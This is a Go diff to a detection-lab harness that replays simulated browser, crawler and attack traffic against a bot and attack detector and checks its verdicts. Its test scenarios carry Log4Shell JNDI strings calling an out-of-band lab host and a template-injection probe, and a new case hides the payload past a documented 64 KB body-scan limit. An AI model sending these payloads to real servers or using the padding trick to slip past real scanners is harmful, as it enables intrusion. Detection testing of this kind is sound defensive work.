@@ -71,6 +71,20 @@ func main() {
 	}
 
 	scenarios := allScenarios()
+	// B1 asserts verified_bot only when this machine can do the same
+	// forward-confirmed reverse DNS VeilGate does; offline it's info-only.
+	dnsOK := googlebotDNSWorks()
+	for i := range scenarios {
+		if scenarios[i].ID != "B1" {
+			continue
+		}
+		if dnsOK {
+			scenarios[i].Expect.WantSignals = append(scenarios[i].Expect.WantSignals, "verified_bot")
+		} else {
+			scenarios[i].Info = true
+			scenarios[i].Note = "no DNS: cannot verify 66.249.66.1, so verified_bot is not asserted"
+		}
+	}
 	if *only != "" {
 		want := map[string]bool{}
 		for _, id := range strings.Split(*only, ",") {
@@ -284,6 +298,16 @@ type Scenario struct {
 	// (e.g. needs live DNS).
 	Info bool
 	Note string
+
+	stats *runStats // filled while the scenario runs
+}
+
+// runStats records what a scenario actually sent, so evaluation can tell a
+// scenario that ran from one whose requests failed or went missing.
+type runStats struct {
+	mu     sync.Mutex
+	sent   int
+	errors []string
 }
 
 // Runner sends requests through VeilGate as a given client.
@@ -291,8 +315,6 @@ type Runner struct {
 	base   string
 	client *http.Client
 	sc     *Scenario
-	mu     sync.Mutex
-	errors []string
 }
 
 type req struct {
@@ -332,20 +354,26 @@ func (rn *Runner) do(q req) int {
 	} else {
 		r.Header.Set("X-Forwarded-Proto", "http")
 	}
+	rn.sc.stats.mu.Lock()
+	rn.sc.stats.sent++
+	rn.sc.stats.mu.Unlock()
 	resp, err := rn.client.Do(r)
 	if err != nil {
 		rn.fail(err)
 		return 0
 	}
-	_, _ = io.Copy(io.Discard, resp.Body)
+	_, err = io.Copy(io.Discard, resp.Body)
 	resp.Body.Close()
+	if err != nil {
+		rn.fail(fmt.Errorf("%s %s: reading body: %w", q.method, q.path, err))
+	}
 	return resp.StatusCode
 }
 
 func (rn *Runner) fail(err error) {
-	rn.mu.Lock()
-	rn.errors = append(rn.errors, err.Error())
-	rn.mu.Unlock()
+	rn.sc.stats.mu.Lock()
+	rn.sc.stats.errors = append(rn.sc.stats.errors, err.Error())
+	rn.sc.stats.mu.Unlock()
 }
 
 const (
@@ -434,7 +462,10 @@ func spaVisit(rn *Runner, ip, ua string, https bool, polls int) {
 
 func allScenarios() []Scenario {
 	var s []Scenario
-	add := func(sc Scenario) { s = append(s, sc) }
+	add := func(sc Scenario) {
+		sc.stats = &runStats{}
+		s = append(s, sc)
+	}
 
 	// ---------------- People ----------------
 	add(Scenario{ID: "H1", Kind: "human", Title: "Chrome on HTTPS: full single-page-app visit with API calls and polling",
@@ -502,7 +533,6 @@ func allScenarios() []Scenario {
 	// ---------------- Bots ----------------
 	add(Scenario{ID: "B1", Kind: "bot", Title: "Googlebot from Google's network crawls 20 posts (live reverse DNS)",
 		IPs: []string{"66.249.66.1"}, Expect: Expect{MaxDecision: "real"},
-		Note: "verified_bot appears only when this machine can resolve 66.249.66.1",
 		Run: func(rn *Runner) {
 			h := map[string]string{"User-Agent": uaGooglebot, "Accept-Encoding": "gzip, deflate, br", "Accept": "text/html"}
 			rn.do(req{method: "GET", path: "/robots.txt", ip: "66.249.66.1", https: true, hdr: h})
@@ -547,13 +577,22 @@ func allScenarios() []Scenario {
 			rn.do(req{method: "POST", path: "/api/render", ip: "198.51.100.64", https: true, hdr: h, chunked: true,
 				body: `{"tpl":"{{7*7}}","name":"${jndi:ldap://lab.oast.me/a}"}`})
 		}})
-	add(Scenario{ID: "A5", Kind: "attack", Title: "Log4Shell after 70 KB of padding in a JSON body",
+	add(Scenario{ID: "A5", Kind: "attack", Title: "Log4Shell at the start of an oversized (70 KB) JSON body",
 		IPs: []string{"198.51.100.65"}, Expect: Expect{MinDecision: "tarpit", WantSignals: []string{"injection_marker"}},
 		Run: func(rn *Runner) {
 			h := browser(uaChrome, "empty", true, true)
 			h["Content-Type"] = "application/json"
 			rn.do(req{method: "POST", path: "/api/import", ip: "198.51.100.65", https: true, hdr: h,
 				body: `{"x":"${jndi:ldap://lab.oast.me/a}","pad":"` + strings.Repeat("A", 70*1024) + `"}`})
+		}})
+	add(Scenario{ID: "A12", Kind: "attack", Title: "Log4Shell placed after 70 KB of padding (beyond the 64 KB body scan)",
+		IPs: []string{"198.51.100.240"}, Expect: Expect{MinDecision: "tarpit", WantSignals: []string{"injection_marker"}},
+		Info: true, Note: "known limit: bodies are scanned only in their first 64 KB; reported, never fails the run",
+		Run: func(rn *Runner) {
+			h := browser(uaChrome, "empty", true, true)
+			h["Content-Type"] = "application/json"
+			rn.do(req{method: "POST", path: "/api/import", ip: "198.51.100.240", https: true, hdr: h,
+				body: `{"pad":"` + strings.Repeat("A", 70*1024) + `","x":"${jndi:ldap://lab.oast.me/a}"}`})
 		}})
 	add(Scenario{ID: "A6", Kind: "attack", Title: "ffuf directory brute force: 60 guessed paths",
 		IPs: []string{"198.51.100.66"}, Expect: Expect{MinDecision: "tarpit"},
@@ -656,6 +695,8 @@ type Result struct {
 	Kind         string         `json:"kind"`
 	Title        string         `json:"title"`
 	Requests     int            `json:"requests"`
+	Sent         int            `json:"sent"`
+	Errors       []string       `json:"errors,omitempty"`
 	PeakScore    int            `json:"peak_score"`
 	PeakDecision string         `json:"peak_decision"`
 	Decisions    map[string]int `json:"decisions"`
@@ -707,8 +748,19 @@ func evaluate(scs []Scenario, events []event) Report {
 		}
 		sort.Strings(res.Signals)
 
+		if sc.stats != nil {
+			sc.stats.mu.Lock()
+			res.Sent = sc.stats.sent
+			res.Errors = append([]string(nil), sc.stats.errors...)
+			sc.stats.mu.Unlock()
+		}
+		if len(res.Errors) > 0 {
+			res.Problems = append(res.Problems, fmt.Sprintf("%d request errors (first: %s)", len(res.Errors), res.Errors[0]))
+		}
 		if res.Requests == 0 {
 			res.Problems = append(res.Problems, "no events recorded for this scenario")
+		} else if sc.stats != nil && res.Requests != res.Sent {
+			res.Problems = append(res.Problems, fmt.Sprintf("recorded %d events for %d requests sent", res.Requests, res.Sent))
 		}
 		if x := sc.Expect.MaxDecision; x != "" && rank[res.PeakDecision] > rank[x] {
 			res.Problems = append(res.Problems, fmt.Sprintf("reached %s, allowed at most %s", res.PeakDecision, x))
@@ -798,4 +850,31 @@ func must(err error) {
 		fmt.Fprintln(os.Stderr, "detection-lab:", err)
 		os.Exit(2)
 	}
+}
+
+// googlebotDNSWorks reports whether 66.249.66.1 passes forward-confirmed
+// reverse DNS from this machine.
+func googlebotDNSWorks() bool {
+	ctx, cancel := context.WithTimeout(context.Background(), 5*time.Second)
+	defer cancel()
+	names, err := net.DefaultResolver.LookupAddr(ctx, "66.249.66.1")
+	if err != nil {
+		return false
+	}
+	for _, n := range names {
+		n = strings.TrimSuffix(strings.ToLower(n), ".")
+		if !strings.HasSuffix(n, ".googlebot.com") {
+			continue
+		}
+		addrs, err := net.DefaultResolver.LookupHost(ctx, n)
+		if err != nil {
+			continue
+		}
+		for _, a := range addrs {
+			if a == "66.249.66.1" {
+				return true
+			}
+		}
+	}
+	return false
 }
